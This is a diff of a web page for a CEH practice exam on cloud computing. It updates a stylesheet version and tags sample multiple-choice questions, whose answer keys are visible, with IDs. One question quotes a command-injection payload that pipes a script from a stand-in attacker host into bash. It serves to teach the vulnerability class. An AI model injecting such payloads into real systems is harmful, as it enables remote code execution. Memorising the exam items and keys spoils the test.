@@ -110,8 +110,8 @@
        specific way first, not just the class's existence somewhere in css/style.css. -->
   <link rel="preload" as="style" href="https://fonts.googleapis.com/css2?family=Nunito:wght@400;600;700&family=Playfair+Display:ital,wght@0,600;1,400&display=optional" onload="this.onload=null;this.rel='stylesheet'">
   <noscript><link rel="stylesheet" href="https://fonts.googleapis.com/css2?family=Nunito:wght@400;600;700&family=Playfair+Display:ital,wght@0,600;1,400&display=optional"></noscript>
-  <link rel="preload" as="style" href="/css/style.min.css?v=4bd4c698" onload="this.onload=null;this.rel='stylesheet'">
-  <noscript><link rel="stylesheet" href="/css/style.min.css?v=4bd4c698"></noscript>
+  <link rel="preload" as="style" href="/css/style.min.css?v=a3605fc4" onload="this.onload=null;this.rel='stylesheet'">
+  <noscript><link rel="stylesheet" href="/css/style.min.css?v=a3605fc4"></noscript>
   <style>
     #app{min-height:100vh}
     #nav{min-height:88px}
@@ -266,7 +266,7 @@
       <p><strong>28 exam-style questions</strong> covering <strong>4% of the CEH exam</strong>. Instant feedback on every answer, progress tracking, no signup required.</p>
       <p>This domain is part of the <a href="/ceh/">Certified Ethical Hacker (CEH) practice test</a>. Each question is tagged by exam objective and difficulty so you can drill exactly the areas you need.</p>
       <h2>Sample Questions</h2>
-      <details class="seo-sample-q">
+      <details class="seo-sample-q" data-qb-q="ceh/cloud-computing/1">
         <summary>Which three terms correctly identify the primary cloud computing service models as defined by NIST SP 800-145?</summary>
         <ul class="seo-sample-answers">
             <li class="seo-sample-answer seo-sample-correct">A. Infrastructure as a Service (IaaS), Platform as a Service (PaaS), and Software as a Service (SaaS)</li>
@@ -276,7 +276,7 @@
         </ul>
         <p class="seo-sample-explain">NIST SP 800-145 defines three cloud service models: IaaS (provider manages physical infrastructure and virtualization; customer manages OS, middleware, and applications), PaaS (provider manages OS and runtime; customer manages applications and data), and SaaS (provider manages the entire stack; customer manages only user-level configuration and data).</p>
       </details>
-      <details class="seo-sample-q">
+      <details class="seo-sample-q" data-qb-q="ceh/cloud-computing/3">
         <summary>Which cloud deployment model connects on-premises infrastructure with public cloud resources via dedicated network links or VPN, allowing workloads to move between environments based on capacity or compliance requirements?</summary>
         <ul class="seo-sample-answers">
             <li class="seo-sample-answer">A. Community cloud, shared infrastructure for organizations with common interests</li>
@@ -286,7 +286,7 @@
         </ul>
         <p class="seo-sample-explain">A hybrid cloud integrates on-premises (or private cloud) infrastructure with public cloud resources, connected via dedicated links (such as AWS Direct Connect or Azure ExpressRoute) or VPN. This allows organizations to keep sensitive workloads on-premises while leveraging public cloud capacity for scalability, or to burst to the cloud during peak demand.</p>
       </details>
-      <details class="seo-sample-q">
+      <details class="seo-sample-q" data-qb-q="ceh/cloud-computing/2">
         <summary>A startup wants to deploy a web application without managing the underlying operating system, web server software, or runtime environment, they want to focus only on writing and deploying application code. Which cloud service model BEST meets this requirement?</summary>
         <ul class="seo-sample-answers">
             <li class="seo-sample-answer">A. IaaS, because it provides the most infrastructure flexibility</li>
@@ -296,7 +296,7 @@
         </ul>
         <p class="seo-sample-explain">PaaS (Platform as a Service) is specifically designed for this use case, the cloud provider manages the OS, web server, runtime environment, and middleware, while the customer deploys and manages only the application code and its data. AWS Elastic Beanstalk, Google App Engine, and Heroku are common PaaS examples.</p>
       </details>
-      <details class="seo-sample-q">
+      <details class="seo-sample-q" data-qb-q="ceh/cloud-computing/4">
         <summary>A financial institution must keep customer transaction data on dedicated hardware due to regulatory requirements, cannot share compute resources with other organizations, but wants to eliminate on-premises data center capital expenditure. Which cloud deployment model BEST satisfies all three constraints?</summary>
         <ul class="seo-sample-answers">
             <li class="seo-sample-answer">A. Public cloud with VPC isolation and dedicated instances</li>
@@ -306,7 +306,7 @@
         </ul>
         <p class="seo-sample-explain">A private cloud hosted by a managed service provider (MSP) on dedicated hardware meets all three constraints: (1) dedicated hardware satisfies the regulatory isolation requirement, (2) no shared compute with other organizations, and (3) the MSP manages the infrastructure, eliminating on-premises capital expenditure. This is increasingly common among regulated financial institutions using providers such as IBM Cloud or private managed colocation services.</p>
       </details>
-      <details class="seo-sample-q">
+      <details class="seo-sample-q" data-qb-q="ceh/cloud-computing/5">
         <summary>What is the fundamental architectural difference between a container and a traditional virtual machine?</summary>
         <ul class="seo-sample-answers">
             <li class="seo-sample-answer seo-sample-correct">A. Containers share the host OS kernel and isolate at the process level; VMs run separate guest OS instances on a hypervisor</li>
@@ -316,7 +316,7 @@
         </ul>
         <p class="seo-sample-explain">Containers (e.g., Docker) share the host operating system&#39;s kernel and use Linux namespaces and cgroups to isolate processes, filesystems, and network stacks at the OS level. Virtual machines run a complete separate guest OS on top of a hypervisor (Type-1 or Type-2), with no kernel sharing. This makes containers lighter and faster to start, but means a kernel vulnerability can potentially affect all containers on the host.</p>
       </details>
-      <details class="seo-sample-q">
+      <details class="seo-sample-q" data-qb-q="ceh/cloud-computing/11">
         <summary>A development team assigns an IAM role with AdministratorAccess to all Lambda functions to simplify permission management. Why is this practice a CRITICAL security risk in serverless environments?</summary>
         <ul class="seo-sample-answers">
             <li class="seo-sample-answer">A. Lambda functions with AdministratorAccess IAM roles cannot be invoked by API Gateway and will fail at runtime</li>
@@ -326,7 +326,7 @@
         </ul>
         <p class="seo-sample-explain">Lambda functions with AdministratorAccess inherit those permissions at runtime. If an attacker exploits a vulnerability in the function (event injection, vulnerable npm/pip dependency, SSRF to metadata service), they can call any AWS API with full administrative rights, creating backdoor IAM users, exfiltrating all S3 data, deleting resources, or pivoting to other services. The blast radius of a single compromised function equals the blast radius of a compromised AWS root account. OWASP Serverless Top 10 specifically lists over-privileged function permissions as a critical risk (SAS-7).</p>
       </details>
-      <details class="seo-sample-q">
+      <details class="seo-sample-q" data-qb-q="ceh/cloud-computing/14">
         <summary>During a cloud security assessment, a penetration tester discovers an AWS S3 bucket containing unencrypted customer PII that is accessible without any authentication via an unauthenticated HTTP GET request. Which misconfiguration MOST likely caused this public exposure?</summary>
         <ul class="seo-sample-answers">
             <li class="seo-sample-answer">A. Server-side encryption was disabled on the S3 bucket, making objects accessible without decryption keys</li>
@@ -336,7 +336,7 @@
         </ul>
         <p class="seo-sample-explain">AWS S3 public access is controlled by two layers: (1) S3 Block Public Access settings (account-level and bucket-level toggles that override permissive policies) and (2) bucket policies or ACLs that grant s3:GetObject to Principal &#39;*&#39; (all principals). Both must be permissive for a bucket to be publicly accessible without authentication. This combination. Block Public Access disabled and a wildcard-principal bucket policy, is the defining misconfiguration behind S3 data exposure incidents.</p>
       </details>
-      <details class="seo-sample-q">
+      <details class="seo-sample-q" data-qb-q="ceh/cloud-computing/10">
         <summary>A Lambda function receives a filename parameter from an API Gateway request and constructs a shell command: os.system(&#39;convert &#39; + filename + &#39; output.png&#39;). An attacker submits the value &#39;input.jpg; curl http://attacker.com/shell.sh | bash&#39;. Which vulnerability class does this represent?</summary>
         <ul class="seo-sample-answers">
             <li class="seo-sample-answer">A. Insecure Direct Object Reference (IDOR), the attacker is accessing another user&#39;s file</li>
